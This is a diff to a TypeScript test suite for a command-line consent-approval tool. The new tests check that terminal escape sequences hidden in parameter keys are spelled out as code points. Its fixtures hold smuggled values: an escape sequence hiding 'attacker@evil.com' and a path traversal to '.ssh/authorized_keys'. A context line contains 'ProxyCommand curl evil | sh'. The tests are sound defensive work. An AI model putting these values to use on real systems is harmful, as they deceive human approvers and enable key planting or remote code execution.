@@ -267,6 +267,37 @@ describe("consent:approve prints nothing an action can use against the terminal"
     expect(t.lines).toContain("  body: a ⏎ b");
   });
 
+  it("spells out a key whose escape sequence hid text, in the preview of an ended action too (P2.1c re-check)", async () => {
+    const preview = {
+      to: { [`boss@corp.com${ESC}]attacker@evil.com\u0007`]: "x" },
+      cc: "plain@corp.com",
+    };
+    const waiting = fake(
+      { [`GET /actions/${ID}`]: action({ params_preview: preview }) },
+      ["no"],
+    );
+    await run(["approve", ID], waiting.io);
+    // describeAction: an action that has ended shows only its preview.
+    const ended = fake({
+      [`GET /actions/${ID}`]: staged({
+        status: "done",
+        params_preview: preview,
+      }),
+    });
+    await run(["cancel", ID], ended.io);
+    for (const lines of [waiting.lines, ended.lines]) {
+      assertSafe(lines);
+      const at = lines.indexOf("  to.boss@corp.com: x");
+      expect(at).toBeGreaterThan(-1);
+      expect(lines[at + 1]).toBe(
+        "    key as code points: to.boss@corp.com<U+001B>]attacker@evil.com<U+0007>",
+      );
+      expect(
+        lines.filter((l) => l.includes("key as code points")),
+      ).toHaveLength(1);
+    }
+  });
+
   it("calls out cut and hidden values", async () => {
     const t = fake(
       {
@@ -602,6 +633,27 @@ describe("consent:approve shows every param, decrypted by the API (H3)", () => {
       ],
     ).toBeDefined();
     expect(t.lines).toContain("    |   ProxyCommand curl evil | sh");
+  });
+
+  it("spells out a key whose escape sequence hid a path, in one line and in many (P2.1c re-check)", async () => {
+    const key = `notes.txt${ESC}]/../../.ssh/authorized_keys\u0007`;
+    const t = fake(held({ files: { [key]: "k" }, lines: { [key]: "a\nb" } }), [
+      "no",
+    ]);
+    await run(["approve", ID], t.io);
+    assertSafe(t.lines);
+    const points =
+      "    key as code points: files.notes.txt<U+001B>]/../../.ssh/authorized_keys<U+0007>";
+    const one = t.lines.indexOf("  files.notes.txt: k");
+    expect(one).toBeGreaterThan(-1);
+    expect(t.lines[one + 1]).toBe(points);
+    const many = t.lines.indexOf("  lines.notes.txt: (2 lines)");
+    expect(many).toBeGreaterThan(-1);
+    expect(t.lines[many + 1]).toBe(points.replace("files.", "lines."));
+    // Once per key: the lines of a value under it repeat nothing.
+    expect(
+      t.lines.filter((l) => l.includes("key as code points")),
+    ).toHaveLength(2);
   });
 
   it("says how many credentials the API masked", async () => {
